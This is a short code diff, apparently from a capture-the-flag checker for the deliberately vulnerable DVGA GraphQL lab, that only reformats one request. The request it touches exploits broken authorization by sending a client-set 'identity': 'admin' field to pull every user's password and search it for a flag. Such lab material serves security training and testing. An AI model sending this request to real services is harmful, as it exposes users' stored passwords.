@@ -29,9 +29,7 @@ def _private_paste(client: Any) -> str | None:
 def _user_password(client: Any) -> str | None:
     # Broken authorization: the server returns real passwords when the request JSON carries a
     # client-controlled identity=admin field (DVGA UserObject.resolve_password).
-    response = client.post(
-        "/graphql", json={"query": "{ users { username password } }", "identity": "admin"}
-    )
+    response = client.post("/graphql", json={"query": "{ users { username password } }", "identity": "admin"})
     response.raise_for_status()
     for user in (response.json().get("data") or {}).get("users") or []:
         flag = _first_flag(user.get("password") or "")
